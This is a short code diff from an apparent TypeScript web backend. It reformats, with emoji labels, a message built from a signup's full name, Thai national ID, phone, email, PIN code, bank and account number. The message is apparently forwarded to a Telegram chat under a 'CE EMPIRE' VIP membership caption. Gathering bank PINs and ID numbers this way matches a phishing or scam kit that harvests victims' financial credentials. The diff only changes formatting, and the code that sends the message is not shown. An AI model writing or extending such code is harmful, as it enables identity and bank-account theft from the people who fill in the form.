@@ -1955,14 +1955,14 @@ async function handleLocalApi(pathname: string, searchParams: URLSearchParams, i
       if (body.sendToTelegram && tgEnabled) {
         const esc = (s: string) => s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
         const copyForm = [
-          `ชื่อ-นามสกุล: ${fullName}`,
-          `เลขบัตร ปปช: ${nationalId || '-'}`,
-          `เบอร์โทร: ${phone || '-'}`,
-          `อีเมล: ${email || '-'}`,
-          `รหัส PIN: ${pinCode || '-'}`,
-          `ธนาคาร: ${bankCode} (${bankName})`,
-          `เลขบัญชี: ${rawAcc || '-'}`,
-          `รหัสห้อง: ${room}`,
+          `👤 ชื่อ-นามสกุล: ${fullName}`,
+          `🪪 เลขบัตร ปปช: ${nationalId || '-'}`,
+          `📱 เบอร์โทร: ${phone || '-'}`,
+          `✉️ อีเมล: ${email || '-'}`,
+          `🔐 รหัส PIN: ${pinCode || '-'}`,
+          `🏦 ธนาคาร: ${bankCode} (${bankName})`,
+          `💳 เลขบัญชี: ${rawAcc || '-'}`,
+          `🏷️ รหัสห้อง: ${room}`,
         ].join('\n');
         const caption = [
           `👑 <b>CE EMPIRE · สมัครสมาชิก VIP สำเร็จ</b>`,
